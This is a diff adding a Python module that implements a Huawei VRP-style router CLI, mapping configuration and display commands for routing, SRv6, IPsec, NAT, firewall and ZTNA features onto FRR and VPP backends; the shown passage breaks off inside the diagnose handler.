@@ -1,0 +1,944 @@
+"""华为 VRP 风格命令行。视图可切换，配置下发到 FRR / VPP / 扩展引擎。"""
+
+from __future__ import annotations
+
+import argparse
+import json
+import os
+import shlex
+import sys
+from pathlib import Path
+
+from .backend import CommandError, LiveBackend
+from .node import Node, prefix_len
+from .profile import FeatureDisabled, load_profile
+
+
+class Shell:
+    def __init__(self, node: Node):
+        self.node = node
+        self.stack = ["user"]
+        self.ctx: dict = {}
+
+    @property
+    def view(self) -> str:
+        return self.stack[-1]
+
+    def prompt(self) -> str:
+        name = self.node.sysname
+        v = self.view
+        if v == "user":
+            return f"<{name}>"
+        if v == "system":
+            return f"[{name}]"
+        if v == "interface":
+            return f"[{name}-{self.ctx.get('if', 'if')}]"
+        if v == "ospf":
+            return f"[{name}-ospf-{self.ctx.get('ospf', '1')}]"
+        if v == "ospf-area":
+            return f"[{name}-ospf-{self.ctx.get('ospf', '1')}-area-{self.ctx.get('area')}]"
+        if v == "bgp":
+            return f"[{name}-bgp]"
+        if v == "isis":
+            return f"[{name}-isis-{self.ctx.get('isis')}]"
+        if v == "acl":
+            return f"[{name}-acl-{self.ctx.get('acl')}]"
+        if v == "srv6":
+            return f"[{name}-segment-routing-ipv6]"
+        if v == "locator":
+            return f"[{name}-locator-{self.ctx.get('locator')}]"
+        if v == "bfd":
+            return f"[{name}-bfd]"
+        if v == "bfd-sess":
+            return f"[{name}-bfd-{self.ctx.get('bfd')}]"
+        return f"[{name}-{v}]"
+
+    def run_lines(self, lines: list[str], source: str = "cli") -> str:
+        out = []
+        for raw in lines:
+            line = raw.strip()
+            if not line or line.startswith("#") or line.startswith("!"):
+                continue
+            text = self.execute(line, source=source)
+            if text:
+                out.append(text)
+            if text == "__EXIT__":
+                break
+        return "\n".join(out)
+
+    def execute(self, line: str, source: str = "cli") -> str:
+        try:
+            result = self._execute(line)
+        except FeatureDisabled as exc:
+            result = f"Error: {exc.detail}"
+        except (CommandError, ValueError) as exc:
+            result = f"Error: {exc}"
+        if result != "__EXIT__":
+            self._after(line, result or "", source)
+        return result
+
+    def _after(self, line: str, result: str, source: str) -> None:
+        self.node.audit(source, line, result)
+        if result.startswith("Error:"):
+            return
+        if line == "save" or line.startswith("display") or line.startswith("diagnose"):
+            return
+        self.node.applied_cli.append(line)
+        self.node.save()
+
+    def _execute(self, line: str) -> str:
+        if line in ("?", "help"):
+            return self._help()
+        if line == "save":
+            self.node.write_startup()
+            return "Info: 当前配置已写入启动配置，重启后按此恢复"
+        if line in ("screen-length 0", "screen-length 0 temporary"):
+            return ""
+        if line == "return" or line == "end":
+            self.stack = ["user"]
+            return ""
+        if line == "quit" or line == "exit":
+            if len(self.stack) > 1:
+                self.stack.pop()
+                return ""
+            return "__EXIT__"
+        if line == "system-view":
+            if self.view != "user":
+                return "Error: 已经在系统视图或更深视图，先 quit/return"
+            self.stack.append("system")
+            return ""
+        if line.startswith("display "):
+            return self._display(line[len("display ") :].strip())
+        if line.startswith("diagnose"):
+            return self._diagnose(line)
+        if self.view == "user":
+            return "Error: 请先进入 system-view"
+        return self._config(line)
+
+    def _config(self, line: str) -> str:
+        parts = shlex.split(line)
+        if not parts:
+            return ""
+        if parts[0] == "sysname" and len(parts) >= 2:
+            self.node.sysname = parts[1]
+            self.node.save()
+            return ""
+        if parts[0] == "interface" and len(parts) >= 2:
+            spec = self.node.ensure_if(parts[1])
+            self.ctx["if"] = spec["huawei"]
+            self.ctx["spec"] = spec
+            self.stack.append("interface")
+            self.node.save()
+            return ""
+        if self.view == "interface":
+            return self._if_cmd(parts)
+        if parts[:2] == ["ip", "route-static"] and len(parts) >= 5:
+            pref = 60
+            if "preference" in parts:
+                pref = int(parts[parts.index("preference") + 1])
+            self.node.add_route("ipv4", parts[2], parts[3], parts[4], pref)
+            self.node.save()
+            return ""
+        if parts[:2] == ["ipv6", "route-static"] and len(parts) >= 5:
+            self.node.add_route("ipv6", parts[2], parts[3], parts[4], 60)
+            self.node.save()
+            return ""
+        if parts[:3] == ["undo", "ip", "route-static"] and len(parts) >= 6:
+            cidr = parts[3] if "/" in parts[3] else f"{parts[3]}/{prefix_len(parts[4])}"
+            self.node.undo_route("ipv4", cidr, parts[5])
+            self.node.save()
+            return ""
+        if parts[0] == "ospf" and len(parts) >= 4 and parts[2] == "router-id":
+            self.node.set_ospf(parts[1], parts[3])
+            self.ctx["ospf"] = parts[1]
+            self.stack.append("ospf")
+            self.node.save()
+            return ""
+        if parts[0] == "ospfv3":
+            self.node.require("ospfv3")
+            return "OSPFv3 已启用"
+        if self.view == "ospf" and parts[0] == "area":
+            self.ctx["area"] = parts[1]
+            self.stack.append("ospf-area")
+            return ""
+        if self.view == "ospf-area" and parts[0] == "network" and len(parts) >= 3:
+            self.node.ospf_network(parts[1], parts[2], self.ctx.get("area", "0.0.0.0"))
+            self.node.save()
+            return ""
+        if parts[0] == "bgp" and len(parts) >= 2 and parts[1].isdigit():
+            rid = "10.0.0.1"
+            self.node.set_bgp(parts[1], rid)
+            self.ctx["bgp"] = parts[1]
+            self.stack.append("bgp")
+            self.node.save()
+            return ""
+        if self.view == "bgp" and parts[0] == "router-id":
+            self.node.set_bgp(self.node.bgp["asn"], parts[1])
+            self.node.save()
+            return ""
+        if self.view == "bgp" and parts[0] == "peer" and "as-number" in parts:
+            self.node.bgp_peer(parts[1], parts[3])
+            self.node.save()
+            return ""
+        if parts[0] == "isis" and len(parts) >= 2:
+            self.ctx["isis"] = parts[1]
+            self.stack.append("isis")
+            return ""
+        if self.view == "isis" and parts[0] == "network-entity":
+            self.ctx["net"] = parts[1]
+            return ""
+        if self.view == "isis" and parts[0] == "is-level":
+            self.node.set_isis(self.ctx["isis"], self.ctx.get("net", "49.0001.0000.0000.0001.00"), parts[1])
+            self.node.save()
+            return ""
+        if parts[0] == "rip":
+            self.node.set_rip(parts[1] if len(parts) > 1 else "1", "10.0.0.0/8")
+            self.node.save()
+            return ""
+        if parts[0] == "vlan" and len(parts) >= 2 and parts[1].isdigit():
+            self.node.set_vlan(parts[1])
+            self.ctx["vlan"] = parts[1]
+            self.stack.append("vlan")
+            self.node.save()
+            return ""
+        if self.view == "vlan" and parts[0] == "description":
+            self.node.set_vlan(self.ctx["vlan"], " ".join(parts[1:]).strip('"'))
+            self.node.save()
+            return ""
+        if parts[:2] == ["ip", "vpn-instance"]:
+            self.ctx["vrf"] = parts[2]
+            self.stack.append("vpn")
+            return ""
+        if self.view == "vpn" and parts[0] == "route-distinguisher":
+            self.node.set_vrf(self.ctx["vrf"], parts[1])
+            self.node.save()
+            return ""
+        if self.view == "vpn" and parts[0] in ("ipv4-family", "ipv6-family"):
+            self.stack.append("vpn-af")
+            return ""
+        if parts[0] == "acl" and len(parts) >= 2:
+            self.ctx["acl"] = parts[-1]
+            self.stack.append("acl")
+            return ""
+        if self.view == "acl" and parts[0] == "rule":
+            return self._acl_rule(parts)
+        if parts[:2] == ["evpn", "vni"] and "mac" in parts and "interface" in parts:
+            spec = self.node.ensure_if(parts[parts.index("interface") + 1])
+            self.node.add_l2_evpn(
+                int(parts[2]),
+                parts[parts.index("rd") + 1],
+                parts[parts.index("rt") + 1],
+                parts[parts.index("mac") + 1],
+                spec,
+            )
+            self.node.save()
+            return ""
+        if parts[:2] == ["segment-routing", "ipv6"] or parts == ["segment-routing"]:
+            self.node.require("srv6")
+            self.stack.append("srv6")
+            return ""
+        if self.view == "srv6" and parts[0] == "locator":
+            self.ctx["locator"] = parts[1]
+            self.stack.append("locator")
+            return ""
+        if self.view == "locator" and parts[0] == "prefix":
+            self.node.set_locator(self.ctx["locator"], parts[1], int(parts[2]) if len(parts) > 2 else 64)
+            self.node.save()
+            return ""
+        if self.view == "srv6" and parts[0] == "policy":
+            # policy NAME endpoint IPV6 color N binding-sid SID next SID
+            name = parts[1]
+            endpoint = parts[parts.index("endpoint") + 1]
+            color = int(parts[parts.index("color") + 1])
+            bsid = parts[parts.index("binding-sid") + 1]
+            nxt = parts[parts.index("next") + 1]
+            self.node.add_srv6_policy(name, endpoint, color, bsid, nxt)
+            self.node.save()
+            return ""
+        if self.view == "srv6" and parts[:2] == ["steer", "l3"]:
+            self.node.steer_srv6(parts[2], parts[parts.index("policy") + 1])
+            self.node.save()
+            return ""
+        if self.view == "locator" and parts[0] == "opcode":
+            vpn = ""
+            if "vpn-instance" in parts:
+                vpn = parts[parts.index("vpn-instance") + 1]
+            self.node.add_opcode(parts[1], parts[2], vpn)
+            self.node.save()
+            return ""
+        if parts[0] == "bfd" and len(parts) == 1:
+            self.stack.append("bfd")
+            return ""
+        if self.view == "bfd" and parts[0] == "session":
+            # session NAME peer IP interface IF
+            self.ctx["bfd"] = parts[1]
+            self.ctx["bfd_peer"] = parts[3]
+            self.ctx["bfd_if"] = parts[5]
+            self.ctx["bfd_tx"] = 100
+            self.ctx["bfd_rx"] = 100
+            self.ctx["bfd_mult"] = 3
+            self.stack.append("bfd-sess")
+            return ""
+        if self.view == "bfd-sess" and parts[0] in ("min-tx-interval", "min-rx-interval", "detect-multiplier"):
+            if parts[0] == "min-tx-interval":
+                self.ctx["bfd_tx"] = int(parts[1])
+            elif parts[0] == "min-rx-interval":
+                self.ctx["bfd_rx"] = int(parts[1])
+            else:
+                self.ctx["bfd_mult"] = int(parts[1])
+            spec = self.node.ensure_if(self.ctx["bfd_if"])
+            self.node.add_bfd(
+                self.ctx["bfd"], self.ctx["bfd_peer"], spec,
+                self.ctx["bfd_tx"], self.ctx["bfd_rx"], self.ctx["bfd_mult"],
+            )
+            self.node.save()
+            return ""
+        if parts[:2] == ["apn", "instance"]:
+            self.node.require("apn")
+            self.ctx["apn"] = parts[2]
+            self.ctx["apn_id"] = int(parts[4]) if len(parts) >= 5 and parts[3] == "id" else 1
+            self.stack.append("apn")
+            from .engine import ApnInstance
+
+            self.node.engine.add_apn(ApnInstance(self.ctx["apn"], self.ctx["apn_id"]))
+            self.node.save()
+            return ""
+        if self.view == "apn" and parts[0] == "match":
+            inst = self.node.engine.apn[self.ctx["apn"]]
+            if "destination" in parts:
+                inst.dst = parts[parts.index("destination") + 1]
+            if "source" in parts:
+                inst.src = parts[parts.index("source") + 1]
+            if "protocol" in parts:
+                inst.proto = parts[parts.index("protocol") + 1]
+            if "dest-port" in parts:
+                inst.dport = int(parts[parts.index("dest-port") + 1])
+            self.node.save()
+            return ""
+        if parts[:2] == ["ifit", "instance"]:
+            self.node.require("ifit")
+            self.ctx["ifit"] = parts[2]
+            self.stack.append("ifit")
+            return ""
+        if self.view == "ifit" and parts[0] == "period":
+            self.ctx["ifit_period"] = int(parts[1])
+            return ""
+        if self.view == "ifit" and parts[0] == "flow":
+            from .engine import IfitInstance
+
+            def grab(flag, default=""):
+                return parts[parts.index(flag) + 1] if flag in parts else default
+
+            inst = IfitInstance(
+                name=self.ctx["ifit"],
+                vpn=grab("vpn", "vpn1"),
+                interface=grab("interface", "GE0/0/0"),
+                src=grab("source"),
+                dst=grab("destination"),
+                proto=int(grab("protocol", "17")),
+                sport=int(grab("source-port", "0")),
+                dport=int(grab("dest-port", "0")),
+                period=int(self.ctx.get("ifit_period", 10)),
+                e2e=True,
+                hop=True,
+            )
+            self.node.engine.add_ifit(inst)
+            self.node.save()
+            return ""
+        if parts[0] == "telemetry" and parts[1] == "sample-interval":
+            self.node.telemetry_interval(int(parts[2]))
+            self.node.save()
+            return ""
+        if parts[:2] == ["snmp-agent", "community"]:
+            self.node.require("snmp")
+            self.node.snmp_community = parts[-1]
+            self.node.save()
+            return ""
+        if parts[:2] == ["info-center", "loghost"]:
+            self.node.require("syslog")
+            self.node.syslog.append(parts[2])
+            self.node.note(f"syslog host {parts[2]}")
+            self.node.save()
+            return ""
+        if parts[:2] == ["ntp-service", "unicast-server"]:
+            self.node.ntp_server = parts[2]
+            self.node.save()
+            return ""
+        if parts == ["netconf"]:
+            self.node.require("netconf")
+            self.node.netconf = True
+            self.node.save()
+            return ""
+        if parts[:2] == ["dns", "resolve"]:
+            self.node.require("dns")
+            self.node.dns["enabled"] = True
+            self.node.save()
+            return ""
+        if parts[:2] == ["dns", "server"]:
+            self.node.require("dns")
+            self.node.dns["servers"].append(parts[2])
+            self.node.save()
+            return ""
+        if parts == ["dhcp", "enable"]:
+            self.node.require("dhcp")
+            self.node.dhcp["enabled"] = True
+            self.node.save()
+            return ""
+        if parts[:2] == ["ip", "pool"]:
+            self.node.require("dhcp")
+            self.ctx["pool"] = parts[2]
+            self.node.dhcp["pools"].setdefault(parts[2], {})
+            self.stack.append("pool")
+            self.node.save()
+            return ""
+        if self.view == "pool" and parts[0] == "network":
+            pool = self.node.dhcp["pools"][self.ctx["pool"]]
+            pool["network"] = parts[1]
+            pool["mask"] = parts[3] if len(parts) > 3 else "255.255.255.0"
+            self.node.save()
+            return ""
+        if self.view == "pool" and parts[0] == "gateway-list":
+            self.node.dhcp["pools"][self.ctx["pool"]]["gateway"] = parts[1]
+            self.node.save()
+            return ""
+        if parts[:2] == ["ipsec", "proposal"]:
+            self.node.require("ipsec")
+            self.ctx["proposal"] = parts[2]
+            self.ctx["prop"] = {"encryption": "aes-gcm-128", "mode": "tunnel"}
+            self.stack.append("ipsec-proposal")
+            return ""
+        if self.view == "ipsec-proposal":
+            prop = self.ctx.setdefault("prop", {"encryption": "aes-gcm-128", "mode": "tunnel"})
+            if parts[:2] == ["encapsulation-mode", "tunnel"]:
+                prop["mode"] = "tunnel"
+            elif parts[:2] == ["encapsulation-mode", "transport"]:
+                prop["mode"] = "transport"
+            elif parts[0] == "esp" and parts[1] == "encryption-algorithm":
+                prop["encryption"] = parts[2]
+            elif parts[0] == "transform":
+                prop["transform"] = parts[1]
+            elif parts[:2] == ["tunnel", "local"]:
+                prop["local"] = parts[2]
+            elif parts[:2] == ["tunnel", "remote"]:
+                prop["remote"] = parts[2]
+            self.node.ipsec_proposal(self.ctx["proposal"], **prop)
+            self.node.save()
+            return ""
+        if parts[:2] == ["ike", "proposal"]:
+            self.node.require("ipsec")
+            self.ctx["ike"] = parts[2]
+            self.stack.append("ike")
+            return ""
+        if self.view == "ike":
+            self.node.note("ike " + line)
+            self.node.save()
+            return ""
+        if parts[:2] == ["ipsec", "policy"]:
+            self.ctx["ipsec_policy"] = parts[2]
+            self.node.add_ipsec_policy(parts[2], self.ctx.get("proposal", "1"))
+            self.stack.append("ipsec-policy")
+            self.node.save()
+            return ""
+        if self.view == "ipsec-policy" and parts[0] == "proposal":
+            self.node.add_ipsec_policy(self.ctx["ipsec_policy"], parts[1])
+            self.node.save()
+            return ""
+        if parts[:2] == ["nat66", "static"]:
+            local = parts[parts.index("local") + 1]
+            external = parts[parts.index("external") + 1]
+            self.node.add_nat66(local, external)
+            self.node.save()
+            return ""
+        if parts[:2] == ["nat64", "prefix"]:
+            self.ctx["nat64_prefix"] = parts[2]
+            self.ctx["nat64_plen"] = int(parts[3]) if len(parts) > 3 else 96
+            return ""
+        if parts[:2] == ["nat64", "pool"]:
+            self.node.add_nat64(
+                self.ctx.get("nat64_prefix", "64:ff9b::"),
+                int(self.ctx.get("nat64_plen", 96)),
+                parts[2],
+                parts[3],
+            )
+            self.node.save()
+            return ""
+        if parts[:2] == ["firewall", "zone"]:
+            self.node.require("secpolicy")
+            self.ctx["zone"] = parts[2]
+            self.node.engine.zones.setdefault(parts[2], [])
+            self.stack.append("zone")
+            self.node.save()
+            return ""
+        if self.view == "zone" and parts[:2] == ["add", "interface"]:
+            self.node.engine.zones.setdefault(self.ctx["zone"], []).append(parts[2])
+            self.node.save()
+            return ""
+        if parts[0] == "time-range" and "from" in parts and "to" in parts:
+            self.node.require("secpolicy")
+            self.node.engine.time_ranges[parts[1]] = {
+                "from": parts[parts.index("from") + 1],
+                "to": parts[parts.index("to") + 1],
+            }
+            self.node.save()
+            return ""
+        if parts == ["security-policy"]:
+            self.node.require("secpolicy")
+            self.stack.append("secpolicy")
+            return ""
+        if self.view == "secpolicy" and parts[:2] == ["rule", "name"]:
+            self.ctx["rule"] = parts[2]
+            self.stack.append("sec-rule")
+            return ""
+        if self.view == "sec-rule":
+            rule = self.ctx.setdefault("secrule", {"name": self.ctx.get("rule", "rule")})
+            if parts[0] == "source-zone":
+                rule["src_zone"] = parts[1]
+            elif parts[0] == "destination-zone":
+                rule["dst_zone"] = parts[1]
+            elif parts[0] == "source-address":
+                rule["src_addr"] = parts[1]
+            elif parts[0] == "destination-address":
+                rule["dst_addr"] = parts[1]
+            elif parts[0] == "source-ipv6":
+                rule["src6"] = parts[1]
+            elif parts[0] == "destination-ipv6":
+                rule["dst6"] = parts[1]
+            elif parts[0] == "service":
+                rule["service"] = parts[1]
+            elif parts[0] == "application":
+                rule["application"] = parts[1]
+            elif parts[0] == "time-range":
+                rule["time_range"] = parts[1]
+            elif parts[0] == "mac-address":
+                rule["mac"] = parts[1]
+            elif parts[0] == "action":
+                rule["action"] = parts[1]
+            from .engine import SecurityPolicy
+
+            self.node.engine.policies = [
+                p for p in self.node.engine.policies if getattr(p, "name", None) != rule["name"]
+            ]
+            self.node.engine.policies.append(SecurityPolicy(
+                name=rule["name"],
+                src_zone=rule.get("src_zone", "any"),
+                dst_zone=rule.get("dst_zone", "any"),
+                action=rule.get("action", "permit"),
+                src_addr=rule.get("src_addr", "any"),
+                dst_addr=rule.get("dst_addr", "any"),
+                src6=rule.get("src6", ""),
+                dst6=rule.get("dst6", ""),
+                service=rule.get("service", "any"),
+                application=rule.get("application", ""),
+                time_range=rule.get("time_range", ""),
+                mac=rule.get("mac", ""),
+            ))
+            self.node.save()
+            return ""
+        if parts[:2] == ["ztna", "policy"]:
+            self.ctx["ztna"] = parts[2]
+            self.ctx["ztna_body"] = {"name": parts[2], "users": [], "min_score": 0, "action": "permit", "dest": "any"}
+            self.stack.append("ztna")
+            return ""
+        if self.view == "ztna":
+            body = self.ctx["ztna_body"]
+            if parts[0] == "user":
+                body["users"].append(parts[1])
+            elif parts[0] == "min-score":
+                body["min_score"] = int(parts[1])
+            elif parts[0] == "action":
+                body["action"] = parts[1]
+            self.node.add_ztna(body)
+            self.node.save()
+            return ""
+        if parts == ["ips", "enable"]:
+            n = self.node.enable_ips()
+            self.node.save()
+            return f"Info: IPS 引擎已加载示例签名 {n} 条（目标库 {self.node.engine.capability()['ips_target']}，feed 未挂载）"
+        if parts == ["alg", "enable"]:
+            self.node.require("alg")
+            self.node.note("alg enabled")
+            self.node.save()
+            return ""
+        if parts[0] == "tilfa" or (parts[:3] == ["srv6", "ti-lfa", "enable"]):
+            self.node.require("tilfa")
+            return ""
+        if "vpn-frr" in line:
+            self.node.require("vpn_frr")
+            return ""
+        return f"Error: 无法识别的命令: {line}"
+
+    def _if_cmd(self, parts: list[str]) -> str:
+        spec = self.ctx["spec"]
+        if parts[0] == "description":
+            self.node.set_description(spec, " ".join(parts[1:]).strip('"'))
+        elif parts[:2] == ["ip", "address"] and parts[2] != "dhcp-alloc":
+            self.node.set_ipv4(spec, parts[2], parts[3])
+        elif parts[:3] == ["ip", "address", "dhcp-alloc"]:
+            self.node.require("dhcp")
+            self.node.ifs[spec["huawei"]]["dhcp"] = "client"
+        elif parts[:2] == ["ipv6", "address"]:
+            token = parts[2]
+            if "/" in token:
+                addr, plen = token.split("/")
+            else:
+                addr, plen = token, parts[3]
+            self.node.set_ipv6(spec, addr, int(plen))
+        elif parts == ["shutdown"]:
+            self.node.set_admin(spec, False)
+        elif parts == ["undo", "shutdown"]:
+            self.node.set_admin(spec, True)
+        elif parts[0] == "mtu":
+            self.node.set_mtu(spec, int(parts[1]))
+        elif parts[0] == "speed":
+            self.node.set_speed_duplex(spec, parts[1], None)
+        elif parts[0] == "duplex":
+            self.node.set_speed_duplex(spec, None, parts[1])
+        elif parts[:3] == ["dot1q", "termination", "vid"]:
+            self.node.set_dot1q(spec, int(parts[3]))
+        elif parts[:2] == ["qos", "car"]:
+            cir = int(parts[parts.index("cir") + 1])
+            pir = int(parts[parts.index("pir") + 1]) if "pir" in parts else cir
+            self.node.qos_car(spec, cir, pir)
+        elif parts[0] == "bandwidth":
+            kbps = int(parts[1])
+            self.node.qos_car(spec, kbps, kbps)
+            self.node.ifs[spec["huawei"]]["bandwidth"] = kbps
+        elif parts[:2] == ["isis", "enable"]:
+            self.node.isis_enable_if(spec, parts[2])
+        elif parts[:2] == ["ipsec", "policy"]:
+            self.node.require("ipsec")
+            self.node.ifs[spec["huawei"]]["ipsec_policy"] = parts[2]
+        elif parts[:2] == ["dhcp", "select"]:
+            self.node.require("dhcp")
+            self.node.ifs[spec["huawei"]]["dhcp"] = "server"
+        else:
+            return f"Error: 接口视图无法识别: {' '.join(parts)}"
+        self.node.save()
+        return ""
+
+    def _acl_rule(self, parts: list[str]) -> str:
+        # rule 5 permit tcp source 10.1.1.0 0.0.0.255 destination 10.9.0.0 0.0.0.255 destination-port eq 80
+        rule_id = int(parts[1])
+        action = parts[2]
+        proto = "ip"
+        src = "any"
+        dst = "any"
+        dport = "any"
+        mac = ""
+        app = ""
+        zone = ""
+        src6 = ""
+        dst6 = ""
+        if len(parts) > 3 and parts[3] in ("tcp", "udp", "icmp", "ip"):
+            proto = parts[3]
+        if "source" in parts:
+            src = parts[parts.index("source") + 1]
+            if ":" in src:
+                src6 = src
+        if "destination" in parts:
+            dst = parts[parts.index("destination") + 1]
+            if ":" in dst:
+                dst6 = dst
+        if "destination-port" in parts and "eq" in parts:
+            dport = parts[parts.index("eq") + 1]
+        if "mac-address" in parts:
+            mac = parts[parts.index("mac-address") + 1]
+        if "application" in parts:
+            app = parts[parts.index("application") + 1]
+        if "source-zone" in parts:
+            zone = parts[parts.index("source-zone") + 1]
+        if src not in ("any",) and ":" not in src and "/" not in src and "." in src:
+            # wildcard follows
+            idx = parts.index("source") + 2
+            if idx < len(parts) and "." in parts[idx]:
+                from .node import wildcard_to_cidr
+
+                src = wildcard_to_cidr(src, parts[idx])
+        self.node.acl_rule(
+            self.ctx["acl"], rule_id, action, src=src, dst=dst, src6=src6, dst6=dst6,
+            proto=proto, dport=dport, mac=mac, app=app, zone=zone,
+        )
+        self.node.save()
+        return ""
+
+    def _display(self, what: str) -> str:
+        n = self.node
+        b = n.backend
+        if what in ("version", "version"):
+            frr = b.vtysh("show version") if not isinstance(b, type(n.backend)) else ""
+            # always try; dry returns empty
+            frr = b.vtysh("show version")
+            vpp = b.vpp("show version")
+            return "\n".join(
+                [
+                    "WhiteBox CPE, VRP-style CLI compatibility layer",
+                    f"Software Version : {__import__('ge_ne').__version__}",
+                    f"Profile          : {n.profile.name} ({'安全版' if n.profile.is_security else '路由版'})",
+                    "Control plane    : FRR",
+                    "Data plane       : VPP",
+                    "---- FRR ----",
+                    frr or "(dry)",
+                    "---- VPP ----",
+                    vpp or "(dry)",
+                ]
+            )
+        if what in ("current-configuration", "this"):
+            return n.running_config()
+        if what == "saved-configuration":
+            path = n.root / "startup-config.json"
+            if not path.exists():
+                return "Info: 没有启动配置。在用户视图执行 save"
+            data = json.loads(path.read_text(encoding="utf-8"))
+            return "\n".join(data.get("applied_cli") or []) + "\n"
+        if what == "device":
+            return n.device_text()
+        if what == "clock":
+            import datetime
+            return datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+        if what in ("ip routing-table", "ip routing-table"):
+            return b.vtysh("show ip route") or n.running_config()
+        if what == "ipv6 routing-table":
+            return b.vtysh("show ipv6 route")
+        if what == "ip fib":
+            return b.vpp("show ip fib")
+        if what in ("ip interface brief", "interface brief"):
+            rows = ["Interface                         IP Address/Mask    Physical   Protocol   Media"]
+            for st in n.ifs.values():
+                rows.append(
+                    f"{st['huawei']:<33} {(st.get('ipv4') or 'unassigned'):<18} "
+                    f"{'up' if st.get('admin_up') else 'down':<10} up         {st.get('media')}"
+                )
+            return "\n".join(rows)
+        if what == "interface":
+            return b.vpp("show interface") or "\n".join(st["huawei"] for st in n.ifs.values())
+        if what.startswith("ospf"):
+            return b.vtysh("show ip ospf neighbor") + "\n" + b.vtysh("show ip ospf")
+        if what.startswith("bgp"):
+            return b.vtysh("show bgp summary")
+        if what.startswith("isis"):
+            return b.vtysh("show isis neighbor") + "\n" + b.vtysh("show isis summary")
+        if what.startswith("bfd"):
+            return b.vtysh("show bfd peers") + "\n" + b.vpp("show bfd sessions")
+        if what.startswith("acl"):
+            lines = []
+            for acl, rules in n.engine.acls.items():
+                lines.append(f"ACL {acl}")
+                for r in rules:
+                    lines.append(f" rule {r.rule_id} {r.action} {r.proto} src {r.src} dst {r.dst} dport {r.dport}")
+            lines.append("---- VPP ----")
+            lines.append(b.vpp("show acl-plugin acl"))
+            return "\n".join(lines)
+        if what.startswith("srv6"):
+            n.reconcile_srv6_from_vpp()
+            lines = [f"Locator {n.srv6.get('locator')} {n.srv6.get('prefix')}"]
+            for op in n.srv6.get("opcodes") or []:
+                lines.append(f" {op['sid']} {op['behavior']} vpn {op.get('vpn','')}")
+            for pol in n.srv6.get("policies") or []:
+                lines.append(
+                    f" policy {pol['name']} endpoint {pol['endpoint']} color {pol['color']} "
+                    f"bsid {pol['bsid']} next {pol['next']} steer {pol.get('steer','')}"
+                )
+            lines.append("---- VPP ----")
+            lines.append(b.vpp("show sr localsids"))
+            lines.append(b.vpp("show sr policies"))
+            return "\n".join(lines)
+        if what.startswith("vpn-instance") or what == "ip vpn-instance":
+            text = [f"{name} RD {body['rd']}" for name, body in n.vrfs.items()]
+            text.append(b.vtysh("show vrf"))
+            return "\n".join(text)
+        if what.startswith("vlan"):
+            rows = []
+            for v in n.vlans.values():
+                rows.append(
+                    f"VLAN {v['id']} {v.get('description','')} if {v.get('interface','')} bridge {v.get('bridge','')}"
+                )
+            return "\n".join(rows) or "No VLAN"
+        if what.startswith("evpn") or what.startswith("l2vpn"):
+            rows = ["L2 EVPN"]
+            for item in n.l2evpn:
+                rows.append(
+                    f" vni {item['vni']} rd {item['rd']} rt {item['rt']} mac {item['mac']} {item['interface']}"
+                )
+            rows.append(b.vtysh("show bgp l2vpn evpn route type macip"))
+            rows.append(b.vpp("show bridge-domain"))
+            rows.append(b.vpp("show l2fib verbose"))
+            return "\n".join(rows)
+        if what.startswith("qos"):
+            lines = [f"{k}: CIR {v['cir']} kbps PIR {v['pir']} kbps" for k, v in n.engine.qos.items()]
+            lines.append(b.vpp("show policer"))
+            return "\n".join(lines)
+        if what.startswith("apn"):
+            lines = [f"capacity {__import__('ge_ne.profile', fromlist=['APN_CAPACITY']).APN_CAPACITY} used {len(n.engine.apn)}"]
+            for inst in n.engine.apn.values():
+                lines.append(f" {inst.name} id {inst.apn_id} dst {inst.dst} packets {inst.packets}")
+            return "\n".join(lines)
+        if what.startswith("ifit"):
+            lines = []
+            for inst in n.engine.ifit.values():
+                lines.append(
+                    f"{inst.name} period {inst.period}s vpn {inst.vpn} if {inst.interface} "
+                    f"tx {inst.tx} rx {inst.rx} loss {n.engine.ifit_loss(inst.name)} e2e={inst.e2e} hop={inst.hop}"
+                )
+            return "\n".join(lines) or "No IFIT instance"
+        if what.startswith("ipsec"):
+            if not n.profile.on("ipsec"):
+                n.require("ipsec")
+            lines = [f"capacity policy {__import__('ge_ne.profile', fromlist=['IPSEC_POLICY_CAPACITY']).IPSEC_POLICY_CAPACITY} active {len(n.engine.sas)}"]
+            for sa in n.engine.sas:
+                lines.append(f" SA {sa.get('name')} alg {sa.get('alg')} mode {sa.get('mode')} plane {sa.get('dataplane')}")
+            lines.append("---- VPP ----")
+            lines.append(b.vpp("show ipsec sa"))
+            return "\n".join(lines)
+        if what in ("nat", "nat66", "nat all"):
+            lines = [f"NAT66 {item}" for item in n.engine.nat66]
+            lines.append(b.vpp("show nat66 static mappings"))
+            return "\n".join(lines)
+        if what == "nat64":
+            return f"prefix {n.engine.nat64_prefix} pool {n.engine.nat64_pool}\n" + b.vpp("show nat64 prefix")
+        if what.startswith("ztna"):
+            n.require("ztna")
+            return json.dumps({"policies": n.engine.ztna, "decisions": n.engine.ztna_decisions[-5:]}, ensure_ascii=False, indent=2)
+        if what.startswith("ips") or what.startswith("security engine"):
+            return json.dumps(n.engine.capability(), ensure_ascii=False, indent=2)
+        if what == "security modules" or what == "module":
+            mods = sorted(n.profile.enabled)
+            return "Enabled modules:\n" + "\n".join(f"  {m}" for m in mods)
+        if what in ("logbuffer", "logfile", "audit"):
+            path = n.root / "audit.log"
+            if not path.exists():
+                return "Info: 审计日志为空"
+            lines = path.read_text(encoding="utf-8").splitlines()[-40:]
+            return "\n".join(lines)
+        if what in ("alarm", "alarm active", "trapbuffer"):
+            path = n.root / "alarms.json"
+            if not path.exists():
+                return "Info: 当前无活动告警"
+            data = json.loads(path.read_text(encoding="utf-8"))
+            if not data:
+                return "Info: 当前无活动告警"
+            return "\n".join(f"{k} [{v.get('severity')}] {v.get('ts')} {v.get('text')}" for k, v in data.items())
+        if what in ("cpu", "memory"):
+            return b.vtysh("show memory") if what == "memory" else "CPU: virtualized, see host"
+        if what == "users":
+            return "User-intf  Delay  Type  User\n+ 0        00:00  CLI   console"
+        return f"Error: 不支持的 display {what}"
+
+    def _diagnose(self, line: str) -> str:
+        parts = shlex.split(line)
+        n = self.node
+        if parts[:3] == ["diagnose", "apn", "inject"] or (len(parts) >= 3 and parts[0] == "diagnose" and parts[1] == "apn"):
+            name = parts[-1]
+            blob = n.engine.encapsulate_apn(name, b"\x60" + b"\x00" * 16)
+            n.save()
+            return f"APN DOH+payload {blob[:24].hex()} packets {n.engine.apn[name].packets}"
+        if len(parts) >= 3 and parts[1] == "ifit":
+            name = parts[3] if len(parts) > 3 else parts[2]
+            count = int(parts[parts.index("count") + 1]) if "count" in parts else 4
+            payload = b"\x45" + b"\x00" * 19
+            for i in range(count):
+                n.engine.ifit_mark(name, payload, rx=i % 2 == 1)
+            if count:
